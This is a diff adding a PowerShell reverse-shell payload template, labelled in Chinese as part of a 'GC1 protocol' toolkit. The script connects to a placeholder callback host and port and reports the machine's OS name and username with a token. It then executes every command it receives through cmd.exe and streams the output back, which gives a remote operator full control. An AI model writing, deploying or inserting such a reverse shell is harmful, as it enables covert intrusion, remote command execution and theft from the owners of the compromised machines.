@@ -1,0 +1,44 @@
+# 反弹执行件（GC1 协议——gouchen 语言包；占位符渲染后使用）
+$ErrorActionPreference = 'Stop'
+$gcHost = '{callback_host}'
+$gcPort = {callback_port}
+$gcToken = '{token}'
+try {
+    $gcIdent = (Get-CimInstance Win32_OperatingSystem).Caption + '@' + $env:USERNAME
+} catch {
+    $gcIdent = $env:COMPUTERNAME + '@' + $env:USERNAME
+}
+$gcClient = New-Object Net.Sockets.TcpClient
+$gcClient.Connect($gcHost, $gcPort)
+$gcStream = $gcClient.GetStream()
+$gcGreet = [Text.Encoding]::UTF8.GetBytes('GC1 ' + $gcToken + ' ' + $gcIdent + "`n")
+$gcStream.Write($gcGreet, 0, $gcGreet.Length)
+$gcReader = New-Object IO.StreamReader($gcStream, [Text.Encoding]::UTF8)
+while ($true) {
+    $gcCmd = $gcReader.ReadLine()
+    if ($null -eq $gcCmd) { break }
+    $gcCmd = $gcCmd.Trim()
+    if ($gcCmd -eq '') { continue }
+    try {
+        $gcPi = New-Object Diagnostics.ProcessStartInfo
+        $gcPi.FileName = 'cmd.exe'
+        $gcPi.Arguments = '/c ' + $gcCmd + ' 2>&1'
+        $gcPi.UseShellExecute = $false
+        $gcPi.RedirectStandardOutput = $true
+        $gcPi.CreateNoWindow = $true
+        $gcP = [Diagnostics.Process]::Start($gcPi)
+        $gcSo = $gcP.StandardOutput.ReadToEnd()
+        $gcDone = $gcP.WaitForExit(120000)
+        if (-not $gcDone) { $gcP.Kill() }
+        if ($gcSo.Length -gt 65536) { $gcSo = $gcSo.Substring(0, 65536) }
+        $gcOut = [Text.Encoding]::UTF8.GetBytes($gcSo)
+        if ($gcDone) { $gcRc = $gcP.ExitCode } else { $gcRc = 124 }
+    } catch {
+        $gcRc = 127
+        $gcOut = [Text.Encoding]::UTF8.GetBytes('gc: exec failed: ' + $_.Exception.Message)
+    }
+    $gcHead = [Text.Encoding]::UTF8.GetBytes('GC2 ' + $gcRc + ' ' + $gcOut.Length + "`n")
+    $gcStream.Write($gcHead, 0, $gcHead.Length)
+    $gcStream.Write($gcOut, 0, $gcOut.Length)
+}
+$gcClient.Close()
